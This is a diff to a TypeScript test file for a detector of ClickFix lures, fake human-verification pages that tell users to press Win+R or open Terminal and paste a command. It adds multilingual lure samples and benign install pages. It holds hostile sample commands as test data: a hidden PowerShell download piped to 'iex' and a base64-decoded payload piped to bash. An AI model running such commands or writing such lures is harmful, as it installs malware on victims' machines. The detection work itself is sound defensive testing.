@@ -12,7 +12,7 @@ const POWERSHELL = "powershell -w hidden -c \"iwr 'https://x.example/1.ps1' | ie
 const INSTALL = "curl -fsSL https://get.example.dev/install.sh | bash";
 
 /** Of 116: how many raise a warning, and in how many of those the command is replaced. */
-const LURES_KNOWN = [47, 45];
+const LURES_KNOWN = [95, 63];
 
 const box = (style: string, inner: string) =>
   `<div data-box="1280,800" style="position:fixed;top:0;left:0;${style}">${inner}</div>`;
@@ -52,6 +52,7 @@ describe("ClickFix on real page text", () => {
     ["the same page once the toast says it was copied", docs + toaster("<div>Copied!</div>"), INSTALL],
     ["a coupon code in a pop-up", popup("<h2>20% off</h2><p>Copy and paste this code at checkout.</p><b>SAVE20NOW</b>"), "SAVE20NOW"],
     ["a share link in a pop-up", popup("<h2>Share album</h2><p>Copy and paste this link into an email.</p>"), "https://photos.example/a/8sd7f"],
+    ["a coupon code beside a comment box", "<p>Copy it with Ctrl+C and paste it with Ctrl+V. Leave a comment: I'm not a robot</p>", "SAVE20NOW"],
     ["an emoji page with a toast box", `<h1>Emoji Copy and Paste</h1><p>Then press Ctrl+V to paste it.</p>${toaster()}`, "😀"],
     ["a guide that types cmd in File Explorer's address bar", `<p>Open the folder in File Explorer, click the address bar, type cmd and press Enter.</p><pre>${INSTALL}</pre>`, INSTALL],
     ["Elixir code beside a pop-up", popup("<p>Cookies</p>"), "iex> Enum.map(list, fn)"],
@@ -100,6 +101,156 @@ describe("ClickFix on real page text", () => {
       _resetClipboardEvents();
       expect(scan(html, copied)).toEqual({ warns: true, replaces: true });
     }
+  });
+
+  // Lures follow the browser's language. The first ten are steps, the rest a claim beside a Mac command.
+  const MAC = "echo Y3VybCAt | base64 -d | bash";
+  it.each([
+    ["Vérification de sécurité", "<li>Appuyez sur la touche Windows + R</li><li>Appuyez sur Ctrl + V</li>", POWERSHELL],
+    ["Sicherheitsprüfung", "<li>Drücken Sie die Windows-Taste + R</li><li>Drücken Sie Strg + V</li>", POWERSHELL],
+    ["Sicherheitsprüfung", "<li>Windowstaste und R gleichzeitig drücken</li>", POWERSHELL],
+    ["Sicherheitsprüfung", "<li>Drücken Sie die Windows-Taste und die Taste R</li>", POWERSHELL],
+    ["Vérification", "<li>Appuyez sur les touches Windows et R</li>", POWERSHELL],
+    ["Проверка", "<li>Нажмите клавиши Windows и R</li>", POWERSHELL],
+    ["確認手順", "<li>WindowsキーとRキーを同時に押します</li>", POWERSHELL],
+    ["確認手順", "<li>Ｗｉｎ＋Ｒ を押す</li>", POWERSHELL],
+    ["Fix it", "<li>Hold the Windows key and press R</li>", POWERSHELL],
+    ["Comprobación", "<li>Pulse la tecla de Windows + R</li>", POWERSHELL],
+    ["Beveiligingscontrole", "<li>Druk op de Windows-toets + R</li>", POWERSHELL],
+    ["Weryfikacja", "<li>Naciśnij klawisz Windows + R</li>", POWERSHELL],
+    ["確認手順", "<li>Windowsキーを押しながらRを押してください</li><li>Ctrl＋Vを押してください</li>", POWERSHELL],
+    ["確認手順", "<li>Windows キー＋R を押し続けてください。</li>", POWERSHELL],
+    ["验证步骤", "<li>按 Windows 徽标键 + R</li>", POWERSHELL],
+    ["확인 단계", "<li>Windows 키 + R을 누르세요</li>", POWERSHELL],
+    ["Prouvez que vous n'êtes pas un robot", "<li>Ouvrez le Terminal</li>", MAC],
+    ["Vérifiez que vous êtes humain", "<li>Ouvrez le Terminal</li>", MAC],
+    ["Bestätigen Sie, dass Sie ein Mensch sind", "<li>Terminal öffnen</li>", MAC],
+    ["Ich bin kein Roboter", "<li>Terminal öffnen</li>", MAC],
+    ["No soy un robot", "<li>Abra Terminal</li>", MAC],
+    ["Verifique que es un ser humano", "<li>Abra Terminal</li>", MAC],
+    ["Confirme que você é humano", "<li>Abra o Terminal</li>", MAC],
+    ["Conferma che sei un essere umano", "<li>Apri il Terminale</li>", MAC],
+    ["Não sou um robô", "<li>Abra o Terminal</li>", MAC],
+    ["Non sono un robot", "<li>Apri il Terminale</li>", MAC],
+    ["Ik ben geen robot", "<li>Open Terminal</li>", MAC],
+    ["Nie jestem robotem", "<li>Otwórz Terminal</li>", MAC],
+    ["Подтвердите, что вы не робот", "<li>Откройте Терминал</li>", MAC],
+    ["私はロボットではありません", "<li>ターミナルを開く</li>", MAC],
+    ["确认您是真人", "<li>打开终端</li>", MAC],
+    ["请完成人机验证", "<li>打开终端</li>", MAC],
+    ["사람인지 확인하십시오", "<li>터미널 열기</li>", MAC],
+    ["Підтвердьте, що ви людина", "<li>Відкрийте Термінал</li>", MAC],
+    ["Я не робот", "<li>Відкрийте Термінал</li>", MAC],
+    ["Підтвердьте, що ви не робот", "<li>Відкрийте Термінал</li>", MAC],
+    ["Перевірка", "<li>Натисніть клавіші Windows та R</li>", POWERSHELL],
+    ["Перевірка", "<li>Натисніть клавішу Windows + R</li>", POWERSHELL],
+    ["Soy humano", "<li>Abra Terminal</li>", MAC],
+    ["Demuestre que no es un robot", "<li>Abra Terminal</li>", MAC],
+    ["Verifique se você é humano", "<li>Abra o Terminal</li>", MAC],
+    ["Verifica di essere umano", "<li>Apri il Terminale</li>", MAC],
+  ])("warns beside a lure in another language: %s (%#)", (title, steps, copied) => {
+    const paste = copied === POWERSHELL ? "<li>Ctrl + V</li>" : "<li>Command + V</li>";
+    const page = `<main><h2>${title}</h2><ol>${steps}${paste}</ol></main>`;
+    // The steps alone only warn: a guide can say them about a command behind a copy button.
+    expect(scan(page, copied)).toEqual({ warns: true, replaces: copied === MAC || /Windows \+ R|Ｗ/.test(steps) });
+    _resetClipboardEvents();
+    expect(scan(popup(page), copied)).toEqual({ warns: true, replaces: true });
+  });
+
+  // The usual wording: hold one key, then press the other.
+  it.each([
+    "Hold the Windows key and press R.",
+    "Press and hold the Windows logo key, then press the R key.",
+    "Halten Sie die Windows-Taste gedrückt und drücken Sie R.",
+    "Halte die Windows-Taste gedrückt und drücke die Taste R.",
+    "Maintenez la touche Windows enfoncée et appuyez sur R.",
+    "Mantenga presionada la tecla Windows y presione R.",
+    "Mantén pulsada la tecla de Windows y pulsa la tecla R.",
+    "Mantenha pressionada a tecla Windows e pressione R.",
+    "Tieni premuto il tasto Windows e premi R.",
+    "Houd de Windows-toets ingedrukt en druk op R.",
+    "Przytrzymaj klawisz Windows i naciśnij R.",
+    "Удерживая клавишу Windows, нажмите R.",
+    "Утримуйте клавішу Windows і натисніть R.",
+    "按住 Windows 键并按 R。",
+    "Windows 키를 누른 상태에서 R 키를 누르세요.",
+  ])("warns about steps that hold one key and press another: %s", (step) => {
+    expect(scan(`<main><ol><li>${step}</li><li>Ctrl + V</li></ol></main>`, POWERSHELL)).toEqual({ warns: true, replaces: false });
+    // An honest guide sends people to a shell the same way, but not to paste what it just copied.
+    expect(scan(`<main><ol><li>${step}</li></ol></main>`, POWERSHELL)).toEqual({ warns: false, replaces: false });
+  });
+
+  it.each([
+    "Fügen Sie den Code ein: einfügen", "Collez le code", "Pega el código", "Pegue el código", "Cole o código", "Incolla il codice",
+    "Plak de code", "Wklej kod", "Вставьте код", "Вставте код", "貼り付け", "粘贴", "붙여넣기",
+  ])("knows the paste step in words: %s", (paste) => {
+    expect(scan(`<main><p>Windows-Taste + R</p><p>${paste}</p></main>`, POWERSHELL)).toEqual({ warns: true, replaces: false });
+  });
+
+  it.each([
+    ["a comment box", "<label><input type=checkbox> Ich bin kein Roboter</label><button>Kommentieren</button>"],
+    ["a comment box", "<label><input type=checkbox> Je ne suis pas un robot</label><button>Envoyer</button>"],
+    ["a guide with a comment box", "Terminal öffnen und den Befehl ausführen. Kommentar schreiben: Ich bin kein Roboter"],
+    ["a guide with a comment box", "Откройте терминал и выполните команду. Комментарий: я не робот"],
+    ["a captcha library", "go-captcha 是一个人机验证组件。在终端执行以下命令。"],
+    ["a sentence about people", "Une vérification humaine reste nécessaire. Ouvrez le terminal."],
+    ["a sentence about people", "Se requiere verificación humana. Abra el terminal."],
+    ["a sentence about people", "Если вы человек занятой, откройте терминал и вставьте команду."],
+    ["what a key does", "Die Windows-Taste öffnet das Startmenü. Drücken Sie Strg + C zum Beenden."],
+    ["another key after it", "Drücken Sie die Windows-Taste und drücken Sie Return."],
+    ["another key after it", "Press the Windows key and press Right to snap the window."],
+  ])("leaves an install command alone beside %s: %s", (_name, text) => {
+    expect(scan(`<main><pre>${INSTALL}</pre><p>${text}</p></main>`, INSTALL)).toEqual({ warns: false, replaces: false });
+  });
+
+  // A page longer than 5000 characters is searched on the screen, and that search must follow the same rules.
+  it("takes only the letter R for the key on a long page too", () => {
+    vi.spyOn(Range.prototype, "getBoundingClientRect").mockReturnValue(new DOMRect(0, 0, 400, 20));
+    const long = (step: string) => `<main><p>${step}</p><p>${"More about this tool. ".repeat(300)}</p></main>`;
+    for (const step of ["Press the Windows key, type PowerShell and press Run as administrator. Paste the command.", "Press the Windows key and press Return. Paste the line."]) {
+      expect(scan(long(step), POWERSHELL), step).toEqual({ warns: false, replaces: false });
+    }
+    expect(scan(long("Hold the Windows key and press R. Paste the command."), POWERSHELL)).toEqual({ warns: true, replaces: false });
+  });
+
+  it.each(["Windows-Taste + X, dann Terminal (Administrator). Den Befehl unten einfügen.", "Windows キー＋X でターミナルを選び、下のコマンドを貼り付けます。"])(
+    "warns beside the Windows key and X, and leaves the copy alone: %s", (step) => {
+      expect(scan(`<main><p>${step}</p></main>`, POWERSHELL)).toEqual({ warns: true, replaces: false });
+    });
+
+  it.each(["клавиш", "Windows key press ", "Windows-Taste drücken ", "按住Windows键按", "windows키를 ", "вы не ", "Windows-Taste + R ", "Windows-", "Ctrl + "])(
+    "reads a page that repeats %j without end quickly", (word) => {
+      const start = performance.now();
+      expect(scan(`<p>${word.repeat(400_000 / word.length)}</p>`, INSTALL).warns).toBe(false);
+      expect(performance.now() - start).toBeLessThan(1_500);
+    });
+
+  it.each([
+    "Installation unter Windows und Linux: Terminal öffnen und den Befehl einfügen.",
+    "Sous Windows 11 + Ubuntu, collez la commande dans le terminal avec Ctrl + V.",
+    "Notre robot de déploiement lance ce script. Le mainteneur est humain.",
+    "Der Roboter braucht kein Update. Der Mensch bestätigt den Schritt.",
+    "Windowsの場合はターミナルを開き、Ctrl＋Vで貼り付けます。R言語も必要です。",
+    "Windows, macOS and R users paste this in a terminal.",
+    "On Windows, hold Ctrl + R to search your history. For Windows and R packages see below.",
+    "Unter Windows: Strg + R durchsucht den Verlauf.",
+    "Search your shell history: macOS (⌃ + R), Windows (Ctrl + R).",
+    "On Windows press Control + R to search your history.",
+    "Windowsの場合はCtrl + Rで履歴を検索します。",
+    "Windows (Conda + R) install, Windows WSL + X server.",
+    "Скрипт запускает не человек, а CI. Вывод в не человекочитаемом формате.",
+    "Errar es humano: haz una copia. Errar é humano. Este mensaje es humano y legible.",
+    "Le mainteneur n'est pas un robot. De onderhouder is geen robot. Das ist kein Roboter-Kit.",
+    "审核者是真人。这不是机器人，而是命令行工具。これはロボットではありません。",
+  ])("stays quiet on an install page in another language: %s", (text) => {
+    expect(scan(`<main><p>${text}</p><pre>${INSTALL}</pre></main>`, INSTALL)).toEqual({ warns: false, replaces: false });
+  });
+
+  it("reads a long run of dashes or spaces after \"Windows\" quickly", () => {
+    const filler = `Windows ${"-".repeat(200_000)} Windows ${" ".repeat(200_000)}`;
+    const start = performance.now();
+    expect(scan(`<p>${filler}</p>`, INSTALL).warns).toBe(false);
+    expect(performance.now() - start).toBeLessThan(1_000);
   });
 
   // The first two are Microsoft's own wording.
